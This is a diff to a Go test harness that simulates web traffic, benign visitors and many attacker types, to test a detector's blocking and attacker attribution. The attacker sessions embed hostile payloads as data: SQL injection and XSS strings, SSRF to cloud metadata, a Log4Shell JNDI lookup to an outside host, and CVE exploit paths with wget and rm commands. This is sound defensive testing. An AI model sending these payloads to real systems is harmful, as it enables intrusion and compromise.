@@ -53,6 +53,7 @@ var (
 type rHit struct {
 	at                   time.Duration
 	ip, method, path, ua string
+	ja4                  string
 	status               int // 0: the site decides
 }
 
@@ -75,9 +76,9 @@ func (w *rWorld) newIP(kind string, bad bool) string {
 }
 
 type rSess struct {
-	w      *rWorld
-	ip, ua string
-	t      time.Duration
+	w           *rWorld
+	ip, ua, ja4 string // ja4 "": derived from the user agent
+	t           time.Duration
 }
 
 func (w *rWorld) sess(kind string, bad bool, ua string, at time.Duration) *rSess {
@@ -85,7 +86,7 @@ func (w *rWorld) sess(kind string, bad bool, ua string, at time.Duration) *rSess
 }
 
 func (s *rSess) do(method, path string, status int) {
-	s.w.hits = append(s.w.hits, rHit{s.t, s.ip, method, path, s.ua, status})
+	s.w.hits = append(s.w.hits, rHit{s.t, s.ip, method, path, s.ua, s.ja4, status})
 	s.t += time.Duration(20+s.w.r.IntN(250)) * time.Millisecond
 }
 func (s *rSess) get(path string) { s.do("GET", path, 0) }
@@ -338,6 +339,40 @@ func (w *rWorld) normal(r *rand.Rand) {
 			s.wait(590, 610)
 		}
 	}
+	// Traps for the signature library: traffic that looks like probing to a naive list.
+	for range 2 { // a company on the apex domain: Outlook polls autodiscover all day, people browse
+		s := w.sess("outlook_office", false, "Microsoft Office/16.0 (Windows NT 10.0; Microsoft Outlook 16.0.17928; Pro)", 0)
+		for range 4 + r.IntN(4) {
+			s.get("/autodiscover/autodiscover.xml")
+			s.ua = uas[r.IntN(len(uas))]
+			s.page(pages[r.IntN(len(pages))])
+			s.get("/browserconfig.xml")
+			s.ua = "Microsoft Office/16.0 (Windows NT 10.0; Microsoft Outlook 16.0.17928; Pro)"
+			s.wait(600, 1500)
+		}
+	}
+	for range 20 { // newsletter links with an unrendered merge tag
+		s := w.sess("newsletter_click", false, uas[r.IntN(len(uas))], time.Duration(r.IntN(110))*time.Minute)
+		s.page("/?utm_source=newsletter&utm_medium=email&name=" + q("{{first_name}}") + "&ref=" + q("{{ subscriber.id }}"))
+		s.wait(5, 60)
+		s.page(pages[r.IntN(len(pages))])
+	}
+	for range 2 { // a developer testing OAuth against production with a localhost redirect
+		s := w.sess("oauth_developer", false, chrome, time.Duration(r.IntN(60))*time.Minute)
+		for range 6 + r.IntN(8) {
+			s.page("/login?next=" + q("/dashboard"))
+			s.get("/auth/callback?code=4%2F0Aea" + strconv.Itoa(r.IntN(1e6)) + "&state=xyz&redirect_uri=" + q("http://localhost:3000/api/auth/callback/google"))
+			s.do("GET", "/api/auth/session", 401)
+			s.wait(30, 240)
+		}
+	}
+	for range 2 { // an old client stuck on a changed password, retrying on a timer all day
+		s := w.sess("stuck_login_client", false, "okhttp/4.12.0", time.Duration(r.IntN(30))*time.Minute)
+		for range 120 {
+			s.do("POST", "/api/auth/callback/credentials", 401)
+			s.wait(30, 60)
+		}
+	}
 }
 
 // ---- attackers ----
@@ -367,6 +402,35 @@ func (s *rSess) burst(paths []string, lo, hi float64) {
 		s.get(p)
 		s.wait(lo, hi)
 	}
+}
+
+// sqlmapRun: sqlmap's boolean, error, UNION and time tests with its random 4-digit operands and markers.
+func sqlmapRun(r *rand.Rand, base string, n int) []string {
+	var out []string
+	for range n {
+		a := 1000 + r.IntN(9000)
+		tag := fmt.Sprintf("0x71%02x%02x%02x71", 97+r.IntN(26), 97+r.IntN(26), 97+r.IntN(26))
+		out = append(out, base+q([]string{
+			fmt.Sprintf("1 AND %d=%d", a, a), fmt.Sprintf("1 AND %d=%d", a, a+1), fmt.Sprintf("1) AND %d=%d AND (%d=%d", a, a, a+7, a+7),
+			fmt.Sprintf("1 AND (SELECT (CASE WHEN (%d=%d) THEN 1 ELSE 0 END))", a, a), fmt.Sprintf("1 UNION ALL SELECT NULL,NULL,CONCAT(%s,0x4a6b,%s)-- -", tag, tag),
+			fmt.Sprintf("1' AND SLEEP(5) AND 'qXvb'='qXvb' AND %d=%d", a, a),
+		}[r.IntN(6)]))
+	}
+	return out
+}
+
+// wordlist: a dirb/SecLists-style list in its alphabetical order, as brute-forcers send it.
+func wordlist(r *rand.Rand, n int) []string {
+	stems := []string{"about", "access", "account", "admin", "administrator", "ajax", "api", "app", "archive", "assets", "auth", "backup", "bak", "beta", "bin", "blog", "cache", "cgi-bin", "cms", "config", "console", "core", "cron", "css", "data", "db", "debug", "demo", "dev", "dist", "docs", "download", "dump", "editor", "env", "error", "export", "files", "forum", "git", "hidden", "home", "images", "img", "include", "info", "install", "internal", "js", "lib", "log", "logs", "mail", "manage", "media", "old", "panel", "phpinfo", "phpmyadmin", "portal", "private", "public", "release", "scripts", "secret", "server", "setup", "shell", "site", "sql", "src", "staging", "static", "stats", "system", "temp", "test", "tmp", "tools", "upload", "uploads", "user", "users", "vendor", "web", "webadmin", "wp", "www", "xml"}
+	var all []string
+	for _, st := range stems {
+		for _, e := range []string{"", ".php", ".bak", ".old", ".txt", ".zip", ".json", "/"} {
+			all = append(all, "/"+st+e)
+		}
+	}
+	slices.Sort(all)
+	start := r.IntN(len(all) - n)
+	return all[start : start+n]
 }
 
 // fuzz: payloads on real endpoints; endpoint params, plus a few names outside the common list.
@@ -455,12 +519,118 @@ func (w *rWorld) attackers(r *rand.Rand) {
 			s.burst(append(append(append(slices.Clone(admins), backups...), secretsP...), apiDisc...), 0, 0.01)
 		}
 	}
+	// ---- tools with their own fingerprints, and agents driving them ----
+	python := "t13d1812h1_85036bcba153_375ca2c5e164" // a TLS library, whatever agent it claims
+	// sqlmap with its default agent, and again with --random-agent (only its payload grammar tells).
+	for i := range 2 {
+		s := w.sess("sqlmap", true, "sqlmap/1.8.11#stable (https://sqlmap.org)", at())
+		if i == 1 {
+			s.ua, s.ja4 = chrome, python
+		}
+		s.burst(sqlmapRun(r, "/api/products?id=", 90), 0.15, 0.5)
+	}
+	// Directory brute force: ffuf as shipped, and gobuster with a browser agent at a polite pace.
+	{
+		s := w.sess("ffuf", true, "Fuzz Faster U Fool v2.1.0-dev", at())
+		s.burst(wordlist(r, 300), 0.03, 0.12)
+		s = w.sess("gobuster_stealth", true, chrome, at())
+		s.ja4 = "t13d1312h2_f57a46bbacb6_ab7e3b40a677"
+		s.burst(wordlist(r, 250), 0.25, 0.6)
+	}
+	{
+		s := w.sess("nikto", true, "Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000562)", at())
+		s.burst(append(append(append(slices.Clone(admins), backups...), traverse...), "/nikto-test-qKx2.html", "/cgi-bin/printenv", "/servlet/SnoopServlet", "/scripts/"), 0.05, 0.25)
+	}
+	for range 2 {
+		s := w.sess("wpscan", true, "WPScan v3.8.25 (https://wpscan.com/wordpress-security-scanner)", at())
+		wp := []string{"/wp-json/wp/v2/users", "/?author=1", "/wp-content/debug.log", "/xmlrpc.php", "/wp-cron.php", "/readme.html", "/wp-login.php", "/wp-includes/js/jquery/jquery.js"}
+		for _, pl := range []string{"contact-form-7", "elementor", "woocommerce", "revslider", "wp-file-manager", "duplicator", "wpforms-lite", "yoast", "akismet", "jetpack", "really-simple-ssl", "litespeed-cache"} {
+			wp = append(wp, "/wp-content/plugins/"+pl+"/readme.txt")
+		}
+		s.burst(wp, 0.1, 0.6)
+	}
+	// HexStrike-style: an LLM driving the classic tools over MCP from one box, reasoning between calls.
+	for range 2 {
+		s := w.sess("hexstrike_agent", true, "curl/8.5.0", at())
+		s.ja4 = "t13d3112h2_e8f1e7e78f70_6bebaf5329ec"
+		s.burst([]string{"/", "/robots.txt", "/sitemap.xml", "/openapi.json"}, 0.5, 2)
+		for _, step := range []struct {
+			ua    string
+			paths []string
+			lo    float64
+		}{
+			{"Mozilla/5.0 (compatible; Nuclei - Open-source project (github.com/projectdiscovery/nuclei))", append(pick(r, admins, 8), pick(r, secretsP, 6)...), 0.05},
+			{"Fuzz Faster U Fool v2.1.0-dev", wordlist(r, 30), 0.05},
+			{"sqlmap/1.8.11#stable (https://sqlmap.org)", sqlmapRun(r, "/api/search?query=", 14), 0.2},
+			{chrome, []string{"/search?q=" + q(`<svg/onload=alert(1) class=dalfox>`), "/search?q=" + q(`"><img src=x onerror=alert(1) class=dalfox>`)}, 0.3},
+			{"curl/8.5.0", append(pick(r, maps, 2), pick(r, apiDisc, 4)...), 0.5},
+		} {
+			s.wait(8, 45)
+			s.ua = step.ua
+			s.burst(step.paths, step.lo, step.lo*4)
+		}
+	}
+	// PentAGI-style: an agent in a Kali container with a shell and a headless browser, a few calls per thought.
+	for range 2 {
+		s := w.sess("pentagi_agent", true, "python-requests/2.31.0", at())
+		s.ja4 = python
+		steps := [][]string{{"/", "/robots.txt", "/sitemap.xml"}, {"/openapi.json", "/api-docs"}, pick(r, maps, 2), pick(r, apiDisc, 4), fuzz(r, 3),
+			{"/api/oembed?url=" + q("http://k3j2x9.oast.fun/ssrf"), "/share?url=" + q("http://169.254.169.254/latest/meta-data/")}, fuzz(r, 3), pick(r, secretsP, 2), pick(r, traverse, 2)}
+		for i, st := range steps {
+			s.wait(8, 70)
+			s.ua = []string{"python-requests/2.31.0", "curl/8.5.0", "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/120.0.0.0 Safari/537.36"}[i%3]
+			s.burst(st, 0.3, 1.5)
+		}
+	}
 	// Credential stuffing at human pace on the login endpoint (known blind spot: no probe, no payload).
 	{
 		s := w.sess("credential_stuffing", true, chrome, at())
 		for range 150 {
 			s.do("POST", "/api/auth/callback/credentials", 401)
 			s.wait(3, 15)
+		}
+	}
+	for range 2 { // an agent's password spray: ~1 login a second, gives up after 25-35 tries
+		s := w.sess("password_spray", true, "python-requests/2.31.0", at())
+		for range 25 + r.IntN(11) {
+			s.do("POST", "/api/auth/callback/credentials", 401)
+			s.wait(0.6, 1.4)
+		}
+	}
+	// Mass exploitation: botnets firing a handful of CVE exploits at every host they find.
+	cves := []string{"/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", "/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh", "/_ignition/execute-solution",
+		"/index.php?s=/Index/\\think\\app/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=1", "/GponForm/diag_Form?images/",
+		"/boaform/admin/formLogin", "/remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession", "/mgmt/tm/util/bash",
+		"/global-protect/login.esp", "/hedwig.cgi", "/setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm+-rf+/tmp/*", "/shell?cd+/tmp;wget+http://1.2.3.4/x",
+		"/ctrlt/DeviceManager/1", "/device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___", "/_layouts/15/ToolPane.aspx?DisplayMode=Edit&a=/ToolPane.aspx",
+		"/developmentserver/metadatauploader?CONTENTTYPE=MODEL", "/api/v1/totp/user-backup-code/../../system/maintenance/archiving/cloud-server-test-connection"}
+	for range 4 {
+		s := w.sess("cve_spray", true, []string{"Mozilla/5.0", "", "Hello-World/1.0", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/78.0.3904.108 Safari/537.36"}[r.IntN(4)], at())
+		s.ja4 = "t13d1312h2_f57a46bbacb6_ab7e3b40a677"
+		s.burst(pick(r, cves, 4+r.IntN(7)), 0.2, 2)
+	}
+	for range 2 {
+		s := w.sess("webshell_hunter", true, chrome, at())
+		s.ja4 = python
+		var shells []string
+		for _, n := range []string{"c99.php", "r57.php", "alfa.php", "wso.php", "shell.php", "cmd.php", "up.php", "1.php", "xleet.php", "mini.php", "b374k.php", "indoxploit.php", "leaf.php", "wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php"} {
+			shells = append(shells, "/"+n, "/wp-content/uploads/"+n, "/images/"+n)
+		}
+		s.burst(pick(r, shells, 30), 0.1, 0.6)
+	}
+	for range 2 { // Log4Shell spray: the payload rides in the user agent and a parameter
+		s := w.sess("log4shell_spray", true, "${jndi:ldap://k"+strconv.Itoa(r.IntN(1e6))+".oast.fun/a}", at())
+		for range 3 + r.IntN(4) {
+			s.get(pages[r.IntN(len(pages))] + "?x=" + q("${jndi:ldap://k"+strconv.Itoa(r.IntN(1e6))+".oast.fun/a}"))
+			s.wait(0.2, 1)
+		}
+	}
+	for range 2 { // ARTEX left at its default user agent
+		s := w.sess("artex_selfid", true, "artex-pentest/1.0", at())
+		s.burst(recon, 0.3, 1)
+		for _, phase := range [][]string{pick(r, maps, 3), pick(r, apiDisc, 8), fuzz(r, 6), pick(r, secretsP, 3)} {
+			s.wait(8, 30)
+			s.burst(phase, 0.3, 1.2)
 		}
 	}
 	// Residential botnet: 40 IPs, 1-3 secret/backup probes each, over 20 minutes (known blind spot).
@@ -539,6 +709,15 @@ type rOutcome struct {
 	first               time.Duration
 	deniedAll           int
 	inc                 model.Incident // latest
+	actor               *model.Attribution
+}
+
+// expected is the profile each attacker should be labelled with (trap_reader is ambiguous on purpose).
+var expected = map[string]string{
+	"artex_full": "ai_agent", "artex_stealth": "ai_agent", "payload_agent": "ai_agent", "nextjs_hunter": "ai_agent",
+	"hexstrike_agent": "ai_agent", "pentagi_agent": "ai_agent", "nuclei_flood": "template_scanner",
+	"sqlmap": "sqli_tool", "ffuf": "dir_bruteforce", "gobuster_stealth": "dir_bruteforce", "nikto": "vuln_scanner",
+	"wpscan": "cms_scanner", "wp_bot": "cms_scanner|exploit_bot", "low_and_slow": "slow_scanner", "residential_botnet": "distributed", "cve_spray": "exploit_bot", "webshell_hunter": "exploit_bot", "artex_selfid": "ai_agent", "rotating_swarm": "distributed|ai_agent", // an agent's playbook split over proxies is both
 }
 
 var confRank = map[model.Confidence]int{"": 0, model.ConfNone: 0, model.ConfLow: 1, model.ConfMedium: 2, model.ConfHigh: 3}
@@ -570,11 +749,15 @@ func runReality(seed uint64, scale int) map[string]*rOutcome {
 	recent := map[string][]time.Duration{} // per IP, for the system challenge
 	challenged := map[string]time.Duration{}
 	const batch = 5 * time.Second
-	var buf []byte
+	var buf, dump []byte
+	dumpDir := os.Getenv("VEYL_REALITY_DUMP") // the same drain traffic, for benchmarking other detectors on it
 	seq := 0
 	flush := func(end time.Duration) {
 		if len(buf) == 0 {
 			return
+		}
+		if dumpDir != "" {
+			dump = append(dump, buf...)
 		}
 		logs, _ := telemetry.ParseDrain(buf)
 		buf = buf[:0]
@@ -585,7 +768,9 @@ func runReality(seed uint64, scale int) map[string]*rOutcome {
 				continue
 			}
 			o.inc = inc
-			o.inc = inc
+			if inc.Actor != nil {
+				o.actor = inc.Actor
+			}
 			if confRank[inc.Confidence] > confRank[o.conf] {
 				o.conf = inc.Confidence
 			}
@@ -644,7 +829,10 @@ func runReality(seed uint64, scale int) map[string]*rOutcome {
 			src = "firewall"
 		}
 		line := drainLine{ID: strconv.Itoa(seq), Timestamp: ms, Source: src, ProjectID: rProv, DeploymentID: "dpl_7Hq", Host: rHost, Path: h.path, RequestID: reqID, Level: "info", Environment: "production", Proxy: px}
-		if strings.Contains(h.ua, "Chrome") {
+		switch {
+		case h.ja4 != "":
+			line.JA4 = h.ja4
+		case strings.Contains(h.ua, "Chrome"):
 			line.JA4 = "t13d1516h2_8daaf6152771_02713d6af862"
 		}
 		b, _ := json.Marshal(line)
@@ -660,6 +848,20 @@ func runReality(seed uint64, scale int) map[string]*rOutcome {
 		}
 	}
 	flush(next)
+	if dumpDir != "" {
+		truth := []byte("ip\tkind\tbad\tveyl_block\tveyl_conf\tveyl_actor\tveyl_reqs_to_block\n")
+		for ip, o := range out {
+			actor := ""
+			if o.actor != nil {
+				actor = o.actor.Class
+			}
+			truth = fmt.Appendf(truth, "%s\t%s\t%v\t%v\t%s\t%s\t%d\n", ip, o.kind, o.bad, o.recommended, o.conf, actor, o.reqsToDetect)
+		}
+		name := fmt.Sprintf("%s/seed-%d-x%d", dumpDir, seed, scale)
+		if os.WriteFile(name+".ndjson", dump, 0o644) != nil || os.WriteFile(name+".truth.tsv", truth, 0o644) != nil {
+			panic("VEYL_REALITY_DUMP: cannot write " + name)
+		}
+	}
 	return out
 }
 
@@ -677,26 +879,28 @@ func TestReality(t *testing.T) {
 		bad                                        bool
 		units, requests, caught, vercel, high, med int
 		reqs, secs                                 []int
+		labelled, matchSum                         int
+		labels                                     map[string]int
 	}
 	by := map[string]*agg{}
+	correct := func(a *agg, want string) (n int) {
+		for _, c := range strings.Split(want, "|") {
+			n += a.labels[c]
+		}
+		return n
+	}
 	harmed := []string{}
 	for seed := range uint64(seeds) {
 		for ip, o := range runReality(seed+1, scale) {
 			if o.kind == os.Getenv("VEYL_REALITY_EXPLAIN") && (seed == 0 || confRank[o.conf] >= 2) { // why one archetype got the score it did
-				t.Logf("%s %s: %d requests, score %.0f %s, delta %s, families %v", o.kind, ip, o.requests, o.inc.Score, o.inc.Confidence, o.inc.Delta, o.inc.Families)
-				for _, sg := range o.inc.Signals {
-					t.Logf("   %-14s %5.1f  %s", sg.ID, sg.Weight, sg.Observed)
-				}
-			}
-			if o.kind == os.Getenv("VEYL_REALITY_EXPLAIN") && (seed == 0 || confRank[o.conf] >= 2) {
-				t.Logf("%s %s: %d requests, score %.0f %s, delta %s, families %v", o.kind, ip, o.requests, o.inc.Score, o.inc.Confidence, o.inc.Delta, o.inc.Families)
+				t.Logf("%s %s: %d requests, score %.0f %s, delta %s, families %v, actor %+v", o.kind, ip, o.requests, o.inc.Score, o.inc.Confidence, o.inc.Delta, o.inc.Families, o.actor)
 				for _, sg := range o.inc.Signals {
 					t.Logf("   %-14s %5.1f  %s", sg.ID, sg.Weight, sg.Observed)
 				}
 			}
 			a := by[o.kind]
 			if a == nil {
-				a = &agg{bad: o.bad}
+				a = &agg{bad: o.bad, labels: map[string]int{}}
 				by[o.kind] = a
 			}
 			a.units++
@@ -712,6 +916,11 @@ func TestReality(t *testing.T) {
 			}
 			if o.vercel {
 				a.vercel++
+			}
+			if o.actor != nil {
+				a.labelled++
+				a.matchSum += o.actor.Match
+				a.labels[o.actor.Class]++
 			}
 			switch o.conf {
 			case model.ConfHigh:
@@ -750,7 +959,25 @@ func TestReality(t *testing.T) {
 		}
 		fmt.Fprintf(&sb, "%-20s %-6s %6d %8d %7s %6d %6d %7d %8s %8s\n", k, truth, a.units, a.requests, fmt.Sprintf("%d/%d", a.caught, a.units), a.high, a.med, a.vercel, med(a.reqs), med(a.secs))
 	}
+	fmt.Fprintf(&sb, "\nattribution of medium+ incidents\n%-20s %9s %8s %6s  %s\n", "archetype", "labelled", "correct", "match", "labels")
+	for _, k := range kinds {
+		a := by[k]
+		if a.labelled == 0 {
+			continue
+		}
+		var parts []string
+		for c, nn := range a.labels {
+			parts = append(parts, fmt.Sprintf("%s:%d", c, nn))
+		}
+		slices.Sort(parts)
+		fmt.Fprintf(&sb, "%-20s %9s %8d %5d%%  %s\n", k, fmt.Sprintf("%d/%d", a.labelled, a.high+a.med), correct(a, expected[k]), a.matchSum/a.labelled, strings.Join(parts, " "))
+	}
 	t.Log(sb.String())
+	for k, want := range expected {
+		if a := by[k]; a != nil && a.labelled > 0 && float64(correct(a, want)) < 0.75*float64(a.labelled) {
+			t.Errorf("%s: labelled %s %d of %d times, floor 75%%", k, want, correct(a, want), a.labelled)
+		}
+	}
 	if len(harmed) > 0 {
 		t.Errorf("normal visitors Veyl would have blocked: %v", harmed)
 	}
@@ -761,12 +988,14 @@ func TestReality(t *testing.T) {
 	}
 	// Floors, not targets: blocked (recommended) share per attacker, and detected (medium+) for
 	// the two kept below a block on purpose (a robots.txt-ignoring crawler looks like the trap reader).
-	for k, floor := range map[string]float64{"artex_full": 1, "payload_agent": 1, "low_and_slow": 0.9, "artex_stealth": 0.85, "wp_bot": 0.75, "rotating_swarm": 0.7} {
+	for k, floor := range map[string]float64{"artex_full": 1, "payload_agent": 1, "low_and_slow": 0.9, "artex_stealth": 0.85, "wp_bot": 0.75, "rotating_swarm": 0.7,
+		"artex_selfid": 1, "webshell_hunter": 0.75, "sqlmap": 1, "hexstrike_agent": 1, "pentagi_agent": 1} {
 		if a := by[k]; float64(a.caught) < floor*float64(a.units) {
 			t.Errorf("%s: blocked %d of %d, floor %.0f%%", k, a.caught, a.units, floor*100)
 		}
 	}
-	for _, k := range []string{"nextjs_hunter", "trap_reader"} {
+	// Exploit sprays are blocked when correlated with other sources; alone they are flagged for review.
+	for _, k := range []string{"nextjs_hunter", "trap_reader", "credential_stuffing", "password_spray", "cve_spray", "log4shell_spray"} { // flagged for review; credential stuffing is never blocked on its own
 		if a := by[k]; a.high+a.med < a.units {
 			t.Errorf("%s: detected %d of %d", k, a.high+a.med, a.units)
 		}
